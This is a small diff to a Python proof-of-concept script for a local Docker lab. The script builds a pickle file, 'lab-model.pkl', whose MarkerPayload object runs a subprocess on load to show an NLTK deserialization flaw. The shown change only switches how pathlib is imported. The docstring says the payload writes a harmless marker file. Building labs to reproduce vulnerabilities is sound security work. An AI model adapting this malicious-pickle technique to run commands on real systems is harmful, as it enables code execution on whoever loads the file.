@@ -3,13 +3,13 @@
 The payload writes only a fixed marker file under the target process temp dir.
 It is intended for the local broken-branch Docker lab only.
 """
+import pathlib
 import pickle
 import subprocess
 import tempfile
-from pathlib import Path
 
 
-MARKER_PATH = Path(tempfile.gettempdir()) / "nltk-cve-78683-lab-proof.txt"
+MARKER_PATH = pathlib.Path(tempfile.gettempdir()) / "nltk-cve-78683-lab-proof.txt"
 
 
 class MarkerPayload:
@@ -21,6 +21,6 @@ class MarkerPayload:
         )
 
 
-output = Path("lab-model.pkl")
+output = pathlib.Path("lab-model.pkl")
 output.write_bytes(pickle.dumps(MarkerPayload()))
 print(f"Created {output.resolve()} ({output.stat().st_size} bytes)")
